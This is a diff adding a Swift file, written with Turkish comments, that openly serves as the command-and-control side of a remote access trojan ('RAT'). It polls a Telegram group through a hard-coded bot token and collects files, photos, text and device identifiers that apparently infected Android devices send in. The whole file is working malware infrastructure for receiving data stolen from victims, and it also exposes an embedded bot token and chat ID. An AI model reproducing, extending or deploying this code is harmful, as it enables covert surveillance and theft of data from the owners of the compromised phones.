@@ -1,0 +1,236 @@
+// Sources/RAT/PollingServisi.swift
+// Ana bot (@leswes_dark_rat_bot) getUpdates döngüsü. Actor, 409 koruması, offset kalıcı,
+// limit=100 ise hemen sonraki (timeout=0), değilse uzun polling. Batch'te offset ilerlet.
+// Sadece grup ID -5403554619 mesajları alınır. from.id → Cihaz (ana bot kendisi atlanır).
+
+import Foundation
+import Observation
+
+actor PollingServisi {
+    // Ana bot — Swift tarafında sabit (kullanıcı tarafından paylaşıldı; APK içinde değil).
+    private let anaBotToken = "9021287879:AAF5evc7ulipcawf71f55G4y9wHJh0i6eJc"
+    private let anaBotUserId: Int64 = 9021287879 // token prefix; from.id ile karşılaştırma için
+    private let grupChatId: Int64 = -5403554619
+    private let apiBase = "https://api.telegram.org/bot"
+
+    private let store: CihazStore
+    private let offsetKey = "rat_polling_offset_v1"
+    private var gorev: Task<Void, Never>? = nil
+    private var calisiyor = false
+
+    init(store: CihazStore) { self.store = store }
+
+    func baslat() {
+        guard !calisiyor else { return }
+        calisiyor = true
+        gorev = Task { [weak self] in
+            await self?.dongu()
+        }
+    }
+
+    func durdur() {
+        calisiyor = false
+        gorev?.cancel()
+        gorev = nil
+    }
+
+    func yenidenBaslat() {
+        durdur()
+        baslat()
+    }
+
+    private func offsetOku() -> Int {
+        UserDefaults.standard.integer(forKey: offsetKey)
+    }
+
+    private func offsetYaz(_ v: Int) {
+        UserDefaults.standard.set(v, forKey: offsetKey)
+    }
+
+    private func dongu() async {
+        await deleteWebhook()
+        var backoffMs: UInt64 = 500
+        while !Task.isCancelled && calisiyor {
+            do {
+                let limit = 100
+                let offset = offsetOku()
+                let (updates, httpKod) = try await getUpdates(offset: offset, limit: limit, timeout: limit == 100 ? 0 : 25)
+                if httpKod == 409 {
+                    // Aynı token'la başka poll var (uygulama içinden çakışma). Bekle, tekrar dene.
+                    try await Task.sleep(nanoseconds: 3_000_000_000)
+                    continue
+                }
+                if updates.isEmpty {
+                    backoffMs = 500
+                    if limit < 100 {
+                        // uzun polling zaten 25 sn bekledi; hemen tekrar
+                        continue
+                    }
+                    continue
+                }
+                // Batch: tüm update'leri tek seferde işle, offset'i batch sonunda ilerlet
+                var sonOffset = offset
+                var hatali = false
+                await MainActor.run {
+                    self.store.pollAktif = true
+                }
+                for u in updates {
+                    let uid = u.updateId
+                    if uid < sonOffset { continue }
+                    do {
+                        try await isleUpdate(u)
+                        sonOffset = uid + 1
+                    } catch {
+                        hatali = true
+                        // offset'i ilerletme, hatalı update_id'de kal
+                        break
+                    }
+                }
+                if !hatali && sonOffset > offset {
+                    offsetYaz(sonOffset)
+                }
+                backoffMs = 500
+                if updates.count == 100 {
+                    // kuyrukta daha var → hemen sonraki çağrı (timeout=0)
+                    continue
+                }
+            } catch {
+                await MainActor.run { self.store.sonHata = "Poll: \(error.localizedDescription)" }
+                try? await Task.sleep(nanoseconds: backoffMs * 1_000_000)
+                backoffMs = min(backoffMs * 2, 15_000)
+            }
+        }
+    }
+
+    private func deleteWebhook() async {
+        guard let url = URL(string: "\(apiBase)\(anaBotToken)/deleteWebhook") else { return }
+        var req = URLRequest(url: url)
+        req.httpMethod = "POST"
+        _ = try? await URLSession.shared.data(for: req)
+    }
+
+    // MARK: - Telegram modelleri
+
+    struct TGUpdate: Decodable {
+        let update_id: Int
+        let message: TGMessage?
+    }
+    struct TGMessage: Decodable {
+        let message_id: Int
+        let from: TGUser?
+        let chat: TGChat
+        let date: Int
+        let text: String?
+        let caption: String?
+        let document: TGDocument?
+        let photo: [TGPhotoSize]?
+    }
+    struct TGUser: Decodable {
+        let id: Int64
+        let is_bot: Bool?
+        let username: String?
+        let first_name: String?
+    }
+    struct TGChat: Decodable {
+        let id: Int64
+        let type: String?
+        let title: String?
+    }
+    struct TGDocument: Decodable {
+        let file_id: String
+        let file_name: String?
+        let mime_type: String?
+        let file_size: Int?
+    }
+    struct TGPhotoSize: Decodable {
+        let file_id: String
+        let width: Int?
+        let height: Int?
+        let file_size: Int?
+    }
+    struct TGGetUpdatesResp: Decodable {
+        let ok: Bool
+        let result: [TGUpdate]?
+        let error_code: Int?
+        let description: String?
+    }
+
+    private func getUpdates(offset: Int, limit: Int, timeout: Int) async throws -> ([TGUpdate], Int) {
+        var comps = URLComponents(string: "\(apiBase)\(anaBotToken)/getUpdates")!
+        comps.queryItems = [
+            URLQueryItem(name: "offset", value: String(offset)),
+            URLQueryItem(name: "limit", value: String(limit)),
+            URLQueryItem(name: "timeout", value: String(timeout))
+        ]
+        var req = URLRequest(url: comps.url!)
+        req.timeoutInterval = TimeInterval(timeout + 10)
+        let (data, resp) = try await URLSession.shared.data(for: req)
+        let http = (resp as? HTTPURLResponse)?.statusCode ?? 0
+        if http == 409 { return ([], 409) }
+        let decoded = try JSONDecoder().decode(TGGetUpdatesResp.self, from: data)
+        if decoded.ok {
+            return (decoded.result ?? [], http)
+        } else {
+            if decoded.error_code == 409 { return ([], 409) }
+            throw NSError(domain: "TG", code: decoded.error_code ?? http, userInfo: [NSLocalizedDescriptionKey: decoded.description ?? "getUpdates hata"])
+        }
+    }
+
+    // MARK: - Update işleme
+
+    private func isleUpdate(_ u: TGUpdate) async throws {
+        guard let m = u.message else { return }
+        // Sadece grup ID'si eşleşen mesajlar
+        guard m.chat.id == grupChatId else { return }
+        // Ana botun kendi mesajları değil; cihaz botları olmalı (is_bot == true)
+        guard let from = m.from else { return }
+        if from.id == anaBotUserId { return }
+        // from.id != ana bot → cihaz botu. is_bot nil olabilir; username ...bot ile devam.
+
+        let botUsername = from.username ?? "bot_\(from.id)"
+        let tarih = Date(timeIntervalSince1970: TimeInterval(m.date))
+
+        // Metin veya caption etiketten model/androidId çıkar
+        let hamMetin = m.text ?? m.caption ?? ""
+        let (modelEtiketi, aidEtiketi, _) = CihazEtiketi.ayristir(hamMetin)
+
+        let payload: Payload
+        var rawCaption: String? = nil
+        if let doc = m.document {
+            let name = doc.file_name ?? "dosya_\(u.update_id)"
+            payload = .document(fileID: doc.file_id, fileName: name, mimeType: doc.mime_type)
+            rawCaption = m.caption
+        } else if let photos = m.photo, let son = photos.last {
+            payload = .document(fileID: son.file_id, fileName: "foto_\(m.message_id).jpg", mimeType: "image/jpeg")
+            rawCaption = m.caption
+        } else {
+            // Metin mesajı: etiket satırını gövdeden çıkar
+            let (_, _, govde) = CihazEtiketi.ayristir(hamMetin)
+            payload = .text(govde.isEmpty ? hamMetin : govde)
+        }
+
+        let mesaj = CihazMesaji(
+            id: "\(u.update_id)-\(m.message_id)",
+            tarih: tarih,
+            gonderenId: from.id,
+            gonderenKullanici: botUsername,
+            payload: payload,
+            rawCaption: rawCaption
+        )
+
+        await MainActor.run {
+            let cihaz = self.store.cihazGetir(veyaOlustur: from.id, username: botUsername)
+            if let mdl = modelEtiketi, !mdl.isEmpty {
+                if cihaz.model == "Bilinmeyen" || cihaz.model != mdl { cihaz.model = mdl }
+            }
+            if let aid = aidEtiketi, !aid.isEmpty {
+                if let eski = cihaz.androidId, eski != aid {
+                    let uyari = "⚠️ androidId değişti: \(eski) → \(aid)"
+                    if !cihaz.uyarilar.contains(uyari) { cihaz.uyarilar.append(uyari) }
+                }
+                cihaz.androidId = aid
+            }
+            self.store.mesajEkle(cihaz: cihaz, mesaj: mesaj)
+        }
+    }
+}
